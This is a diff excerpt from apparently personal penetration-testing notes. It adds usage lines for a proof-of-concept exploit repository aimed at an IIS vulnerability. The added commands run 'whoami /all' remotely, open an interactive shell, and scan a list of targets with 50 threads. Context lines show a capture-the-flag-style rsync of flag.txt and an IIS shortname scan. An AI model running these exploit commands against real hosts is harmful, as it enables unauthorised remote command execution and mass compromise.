@@ -2151,7 +2151,12 @@ rsync 10.129.228.37::public/flag.txt flag.txt
 	
 	cd /home/max/Exploit/windows_DC/IIS_shortname_Scanner
 	./iis_shortname_scan.py http://192.168.0.200
-	
+*****
+	https://github.com/dr34mhacks/NemesIIS-CVE-2026-142748-POC
+	python3 nemesiis.py --host target.com --cmd "whoami /all"
+	python3 nemesiis.py --host target.com --shell
+	Scan list of targets
+	python3 nemesiis.py -l targets.txt --threads 50
 	
 # Произвольное выполнение файла
 
